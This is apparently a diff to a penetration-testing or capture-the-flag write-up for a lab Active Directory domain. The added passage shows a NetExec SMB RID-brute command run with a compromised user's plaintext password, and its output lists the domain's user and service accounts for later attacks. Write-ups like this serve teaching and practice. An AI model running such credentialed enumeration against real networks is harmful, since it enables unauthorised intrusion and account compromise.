@@ -607,5 +607,24 @@ SMB         10.0.0.4        445    DC01             [+] gearvault.local\b.brown:
 
 This user is now compromised!
 
+```python
+❯❯❯ nxc smb dc01.gearvault.local -u b.brown -p 'BrowN!!!2026' --rid-brute 20000 | grep SidTypeUser | cut -d '\' -f 2 | cut -d ' ' -f 1 | tee users.txt
+Administrator
+Guest
+krbtgt
+DC01$
+SHOP-WEB01$
+b.brown
+a.carter
+d.nguyen
+r.patel
+m.kelly
+c.sanches
+svc-backup
+svc-useradmin
+```
+
+From here ill grab all the users
+
 
 
